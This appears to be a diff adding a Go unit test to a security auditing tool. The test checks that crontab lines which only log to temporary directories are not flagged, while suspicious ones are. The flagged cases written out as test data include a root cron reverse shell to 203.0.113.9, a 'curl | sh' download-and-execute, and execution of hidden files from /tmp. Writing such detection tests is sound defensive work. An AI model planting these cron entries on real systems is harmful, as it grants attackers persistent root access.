@@ -186,3 +186,26 @@ func TestAnAuditedProgramWithASpaceInItsNameIsReported(t *testing.T) {
 		t.Errorf("not reported: %+v", res.Indicators)
 	}
 }
+
+func TestLoggingToATemporaryDirectoryIsNotRunningFromIt(t *testing.T) {
+	for _, cmd := range []string{
+		"0 3 * * * root /usr/local/bin/backup.sh > /tmp/backup.log 2>&1",
+		"0 3 * * * root /usr/bin/job >>/var/tmp/job.log 2>/dev/null",
+		"0 3 * * * root /usr/bin/job &>/tmp/job.log",
+	} {
+		if m := dangerousPart(cmd); m != "" {
+			t.Errorf("%q was read as running %q", cmd, m)
+		}
+	}
+	for _, cmd := range []string{
+		"* * * * * root /tmp/.x >/dev/null 2>&1",
+		"* * * * * root cat /etc/x >/tmp/a;sh /tmp/a",
+		"* * * * * root cat /etc/x >/tmp/a&&/tmp/a",
+		"* * * * * root bash -i >& /dev/tcp/203.0.113.9/443 0>&1",
+		"* * * * * root curl -s http://203.0.113.9/a | sh > /tmp/a.log",
+	} {
+		if dangerousPart(cmd) == "" {
+			t.Errorf("%q was not reported", cmd)
+		}
+	}
+}
